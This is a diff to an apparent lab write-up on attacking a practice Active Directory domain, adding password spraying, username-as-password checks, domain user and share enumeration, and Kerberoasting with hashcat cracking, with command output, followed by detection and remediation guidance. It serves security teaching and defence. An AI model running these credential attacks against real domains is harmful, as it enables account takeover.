@@ -152,6 +152,9 @@ Version: dev (n/a) - 12/08/26 - Ronnie Flathers @ropnop
 2026/12/08 11:11:27 >  [+] VALID USERNAME:       stannis.baratheon@sevenkingdoms.local
 2026/12/08 11:11:27 >  Done! Tested 79 usernames (7 valid) in 0.021 seconds
 ```
+## 3. Valid Username - Looking for Passwords
+
+**Brute Forcing**
 With a valid username list, an attacker can attempt to password spray. It is ideal to get the password policy before this, but valid credentials are needed. Here is an example attempt at using the valid username list, and attempting to find a simple password of someone's first name.
 
 ```bash
@@ -184,11 +187,119 @@ SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.loca
 ...
 
 ```
+We can check the password policy with previously found credentials. This confirms that brute forcing will lock an account for 5 minutes after 5 attempts:
 
+```bash
+$ netexec smb 192.168.56.11 -u robb.stark -p sexywolfy --pass-pol
+SMB         192.168.56.11   445    WINTERFELL       [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL) (domain:north.sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         192.168.56.11   445    WINTERFELL       [+] north.sevenkingdoms.local\robb.stark:sexywolfy (Pwn3d!)
+SMB         192.168.56.11   445    WINTERFELL       [+] Dumping password info for domain: NORTH
+SMB         192.168.56.11   445    WINTERFELL       Minimum password length: 5
+SMB         192.168.56.11   445    WINTERFELL       Password history length: 24
+SMB         192.168.56.11   445    WINTERFELL       Maximum password age: 311 days 2 minutes 
+SMB         192.168.56.11   445    WINTERFELL       
+SMB         192.168.56.11   445    WINTERFELL       Password Complexity Flags: 000000
+SMB         192.168.56.11   445    WINTERFELL           Domain Refuse Password Change: 0
+SMB         192.168.56.11   445    WINTERFELL           Domain Password Store Cleartext: 0
+SMB         192.168.56.11   445    WINTERFELL           Domain Password Lockout Admins: 0
+SMB         192.168.56.11   445    WINTERFELL           Domain Password No Clear Change: 0
+SMB         192.168.56.11   445    WINTERFELL           Domain Password No Anon Change: 0
+SMB         192.168.56.11   445    WINTERFELL           Domain Password Complex: 0
+SMB         192.168.56.11   445    WINTERFELL       
+SMB         192.168.56.11   445    WINTERFELL       Minimum password age: 1 day 4 minutes 
+SMB         192.168.56.11   445    WINTERFELL       Reset Account Lockout Counter: 5 minutes 
+SMB         192.168.56.11   445    WINTERFELL       Locked Account Duration: 5 minutes 
+SMB         192.168.56.11   445    WINTERFELL       Account Lockout Threshold: 5
+SMB         192.168.56.11   445    WINTERFELL       Forced Log off Time: Not Set       
+```
+A simpler approach is to attempt a scan to look for users that have their username as their password. This tries each user once and won't lockout the account. The failed login attempt is still logged on the defending side, however. This yields the account 'hodor' who is also using the password 'hodor'.
 
+```bash
+$ netexec smb targets.txt -u valid_users.txt -p valid_users.txt --no-bruteforce --continue-on-success
+...
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\samwell.tarly:samwell.tarly STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\eddard.stark:eddard.stark STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\sql_svc:sql_svc STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [+] north.sevenkingdoms.local\hodor:hodor 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\cersei.lannister:cersei.lannister STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\jaime.lannister:jaime.lannister STATUS_LOGON_FAILURE
+...
+```
+## 4. Credentialed Enumeration
 
-## Privilege escalation
+Finding cleartext passwords, nt hashes, or kerberos tickets for valid users in a domain opens up the door to credentialed enumeration. With a valid user that we can connect with, we are able to gain much more information about the domain.
 
+Let's use hodor:hodor to find all users in the NORTH.sevenkingdoms.local domain using Impacket's GetADUsers.py tool. Now we have all 16 users for the domain, revealing 6 more that our smb auth didn't detect:
+
+**Enumerate All Domain Users and Shares**
+
+north.sevenkingdoms.local domain:
+```bash
+$ GetADUsers.py -all north.sevenkingdoms.local/hodor:hodor
+Impacket v0.13.0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Querying north.sevenkingdoms.local for information about domain.
+Name                  Email                           PasswordLastSet      LastLogon           
+--------------------  ------------------------------  -------------------  -------------------
+Administrator                                         2026-11-18 12:53:57.074181  2026-11-18 15:42:45.105196 
+Guest                                                 <never>              <never>             
+vagrant                                               2021-05-12 07:38:55.922520  2026-12-08 10:04:08.179817 
+krbtgt                                                2026-11-18 13:48:50.341511  <never>             
+                                                      2026-11-18 13:58:52.798519  <never>             
+arya.stark                                            2026-11-18 14:03:37.335728  <never>             
+eddard.stark                                          2026-11-18 14:03:40.875860  2026-12-08 14:27:14.282814 
+catelyn.stark                                         2026-11-18 14:03:44.184100  <never>             
+robb.stark                                            2026-11-18 14:06:36.146566  2026-12-08 14:31:32.743857 
+sansa.stark                                           2026-11-18 14:06:38.552887  <never>             
+brandon.stark                                         2026-11-18 14:06:41.115277  2026-11-19 10:57:22.254765 
+rickon.stark                                          2026-11-18 14:06:43.599612  <never>             
+hodor                                                 2026-11-18 14:07:19.313969  2026-11-19 11:30:42.797954 
+jon.snow                                              2026-11-18 14:07:04.355000  2026-11-19 16:40:33.776447 
+samwell.tarly                                         2026-11-18 14:07:06.770579  <never>             
+jeor.mormont                                          2026-11-18 14:07:09.196465  <never>             
+sql_svc                                               2026-11-18 14:07:11.634685  2026-12-07 14:13:27.079379
+```
+We can Enumerate SMB Shares with the hodor user:
+
+```bash
+$ nxc smb 192.168.56.11 -u 'hodor' -p 'hodor' -M spider_plus
+...
+SMB         192.168.56.11   445    WINTERFELL       [*] Enumerated shares
+SMB         192.168.56.11   445    WINTERFELL       Share           Permissions     Remark
+SMB         192.168.56.11   445    WINTERFELL       -----           -----------     ------
+SMB         192.168.56.11   445    WINTERFELL       ADMIN$                          Remote Admin
+SMB         192.168.56.11   445    WINTERFELL       C$                              Default share
+SMB         192.168.56.11   445    WINTERFELL       IPC$            READ            Remote IPC
+SMB         192.168.56.11   445    WINTERFELL       NETLOGON        READ            Logon server share 
+SMB         192.168.56.11   445    WINTERFELL       SYSVOL          READ            Logon server share
+...
+```
+**Check Kerberoastable Users**
+
+We can run Impacket's GetUserSPNs.py tool to check for Kerberoastable users. We can save the hashes to an output file for later cracking, or a pass-the-hash attack. We see that on the north.sevenkingdoms.local domain, we get hashes for sansa.stark, jon.snow, and sql_svc.
+
+```bash
+GetUserSPNs.py -request -dc-ip 192.168.56.11 north.sevenkingdoms.local/hodor:hodor -outputfile DC02_kerberoasting.hashes
+Impacket v0.13.0 - Copyright Fortra, LLC and its affiliated companies 
+
+ServicePrincipalName                                 Name         MemberOf                                                    PasswordLastSet             LastLogon                   Delegation  
+---------------------------------------------------  -----------  ----------------------------------------------------------  --------------------------  --------------------------  -----------
+HTTP/eyrie.north.sevenkingdoms.local                 sansa.stark  CN=Stark,CN=Users,DC=north,DC=sevenkingdoms,DC=local        2026-11-18 14:06:38.552887  <never>                                 
+CIFS/winterfell.north.sevenkingdoms.local            jon.snow     CN=Night Watch,CN=Users,DC=north,DC=sevenkingdoms,DC=local  2026-11-18 14:07:04.355000  2026-11-19 16:40:33.776447  constrained 
+HTTP/thewall.north.sevenkingdoms.local               jon.snow     CN=Night Watch,CN=Users,DC=north,DC=sevenkingdoms,DC=local  2026-11-18 14:07:04.355000  2026-11-19 16:40:33.776447  constrained 
+MSSQLSvc/castelblack.north.sevenkingdoms.local       sql_svc                                                                  2026-11-18 14:07:11.634685  2026-12-07 14:13:27.079379              
+MSSQLSvc/castelblack.north.sevenkingdoms.local:1433  sql_svc                                                                  2026-11-18 14:07:11.634685  2026-12-07 14:13:27.079379
+
+cat DC02_kerberoasting.hashes 
+$krb5tgs$23$*sansa.stark$NORTH.SEVENKINGDOMS.LOCAL$north.sevenkingdoms.local/sansa.stark*$d759c318d7725ebc1c2f0aa4be3a46ec$<HASH>
+$krb5tgs$23$*jon.snow$NORTH.SEVENKINGDOMS.LOCAL$north.sevenkingdoms.local/jon.snow*$eb5c1a85fa3532c87ff6ea644edd4f55$<HASH>
+$krb5tgs$23$*sql_svc$NORTH.SEVENKINGDOMS.LOCAL$north.sevenkingdoms.local/sql_svc*$b90ab050f0bb9c0d073b49ef9e03ed91$<HASH>
+```
+We can run hashcat to attempt to crack these, using mode hashcat mode 13100 for Kerberos TGS tickets. We successfully get the password for jon.snow:
+```bash
+hashcat -m 13100 --force -a 0 DC02_kerberoasting.hashes /usr/share/wordlists/rockyou.txt --show 
+$krb5tgs$23$*jon.snow$NORTH.SEVENKINGDOMS.LOCAL$north.sevenkingdoms.local/jon.snow*$eb5c1a85fa3532c87ff6ea644edd4f55$<HASH>:<PASSWORD>
+```
 <!--blue-->
 
 ## What defenders would see
@@ -312,7 +423,61 @@ Get-ADUserResultantPasswordPolicy -Identity hodor
 
 Current NIST guidance (SP 800-63B) favors length and checking against known-bad passwords over forced periodic rotation and complexity rules.
 
+## 4. Kerberoasting
 
+### Summary
+
+Kerberoasting is an attack on service accounts in Active Directory. Any authenticated domain user, however low-privileged, can ask a domain controller for a Kerberos service ticket for any account that has a Service Principal Name (SPN). Part of that ticket is encrypted with a key derived from the service account's password. The attacker saves the ticket and tries to crack it offline, so there are no failed logons, no lockouts, and no further traffic to the target. If the password is weak, the attacker recovers it and gets the service account's access, which is often privileged. Service account passwords are frequently old, set once, and never rotated, which is why this works so often.
+
+In this lab, `GetUserSPNs.py` authenticated as `hodor` and requested tickets for every SPN account in the `north.sevenkingdoms.local` domain. Note that `hodor`'s password was the same as the username, so a single low-value account was enough to start the attack. This ties back to the brute force post.
+
+### Detection
+
+Kerberoasting leaves a trace on the domain controller, but only if the right auditing is on.
+
+| | |
+|---|---|
+| Windows event | **4769**, a Kerberos service ticket was requested |
+| Audit policy | *Advanced Audit Policy > Account Logon > Audit Kerberos Service Ticket Operations* (Success), on the DCs |
+| MITRE ATT&CK | T1558.003, Steal or Forge Kerberos Tickets: Kerberoasting (Credential Access) |
+
+Every Kerberos service ticket request logs a 4769, so the event alone isn't suspicious. These fields make it stand out:
+
+- **Ticket Encryption Type `0x17`** means RC4, which attack tools request because it is much faster to crack than AES (`0x11` and `0x12`). Most modern domains use AES, so RC4 requests are unusual.
+- **Service Name** is a user account, not `krbtgt` and not a computer account (names ending in `$`).
+- **Failure Code `0x0`**, since the requests succeed.
+- **Volume and source.** One account requesting tickets for many different services in a short window, from a host it doesn't normally use.
+
+### Remediation and Prevention
+
+**1. Find your exposure.** List every account with an SPN and how old its password is:
+
+```powershell
+Get-ADUser -Filter {ServicePrincipalName -like "*"} `
+  -Properties ServicePrincipalName, PasswordLastSet, MemberOf, "msDS-SupportedEncryptionTypes" |
+  Select-Object SamAccountName, PasswordLastSet, ServicePrincipalName, MemberOf, "msDS-SupportedEncryptionTypes"
+```
+
+Prioritize accounts that are privileged, have old passwords, or have RC4 enabled.
+
+**2. Make the passwords uncrackable.**
+- Move services to **group Managed Service Accounts (gMSAs)** where the application supports them. AD generates and rotates a very long random password automatically, which removes the cracking problem entirely.
+- For accounts that must stay as normal users, set long random passwords (25 characters or more) and rotate them on a schedule.
+- Apply a fine-grained password policy to service accounts to enforce length.
+
+**3. Force AES instead of RC4.** Set the supported encryption types on each service account, then reset its password so AES keys are generated:
+
+```powershell
+Set-ADUser svc_account -KerberosEncryptionType AES128,AES256
+```
+
+The domain-wide equivalent is the GPO *Network security: Configure encryption types allowed for Kerberos*. Test first, since anything that only supports RC4 will break.
+
+**4. Reduce what can be roasted.**
+- Remove SPNs that are no longer needed (`setspn -D`).
+- Never give SPNs to privileged accounts such as Domain Admins. A cracked service account should not equal domain compromise.
+- Apply least privilege to every service account.
+- 
 <!--end-->
 
 ## References
